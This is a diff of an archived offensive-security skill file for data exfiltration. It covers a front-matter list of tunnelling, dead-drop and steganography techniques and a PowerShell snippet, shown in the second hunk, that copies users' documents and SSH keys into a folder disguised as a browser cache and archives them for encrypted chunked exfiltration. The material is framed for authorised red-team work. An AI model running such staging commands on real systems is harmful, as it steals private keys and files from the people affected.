@@ -1,11 +1,11 @@
-<!-- archived from /root/.hermes/skills/security/offensive-data-exfiltration/SKILL.md on 2026-10-21 -->
-
 ---
 name: offensive-data-exfiltration
 description: "Dense methodology covering DNS exfiltration (dnscat2, iodine, dns2tcp), HTTPS tunneling (domain fronting, CDN abuse, legitimate service channels), ICMP tunneling (icmpsh, ptunnel-ng), cloud storage dead drops (S3 presigned URLs, Azure Blob SAS tokens, GCS signed URLs), email-based exfil (SMTP, EWS, draft method), steganography (image, audio, document metadata), encoding/encryption (base64 chunking, XOR, AES), covert channels (custom protocol tunneling, HTTP header encoding, timing channels), and data staging (compression, splitting, encryption). Tools: dnscat2, iodine, dns2tcp, PacketWhisper, chisel, stunnel, icmpsh, ptunnel-ng, steghide, zsteg, OpenStego. MITRE ATT&CK: T1048 (Exfiltration Over Alternative Protocol), T1041 (Exfiltration Over C2 Channel), T1567 (Exfiltration Over Web Service), T1029 (Scheduled Transfer), T1030 (Data Transfer Size Limits), T1132 (Data Encoding), T1001 (Data Obfuscation). Use when planning or executing data exfiltration during authorized red team engagements or post-exploitation."
 ---
 
-> 归档卡：原目录 `/root/.hermes/skills/security/offensive-data-exfiltration`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/offensive-data-exfiltration/…')`，不要相对 `references/legacy/` 解析。
+<!-- archived from <DSH_HOME>/skills/security/offensive-data-exfiltration/SKILL.md on 2026-10-21 -->
+
+> 归档卡：原目录 `<DSH_HOME>/skills/security/offensive-data-exfiltration`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('<DSH_HOME>/skills/security/offensive-data-exfiltration/…')`，不要相对 `references/legacy/` 解析。
 
 # Data Exfiltration -- Offensive Methodology
 
@@ -469,7 +469,7 @@ sha256sum /tmp/.cache/updates/chunk_* > /tmp/.cache/updates/manifest.sha256
 ```powershell
 $s = "$env:LOCALAPPDATA\Microsoft\Windows\WebCache\V01"
 New-Item -ItemType Directory -Force -Path $s | Out-Null
-Copy-Item "C:\Users\*\Documents\*.docx","C:\Users\*\.ssh\*" $s -Force 2>$null
+Copy-Item "C:\Users\<USER>\Documents\*.docx","C:\Users\<USER>\.ssh\*" $s -Force 2>$null
 Compress-Archive -Path "$s\*" -DestinationPath "$s\update.zip" -Force
 # Encrypt with .NET AES, prepend IV to ciphertext, split into 64KB chunks
 ```
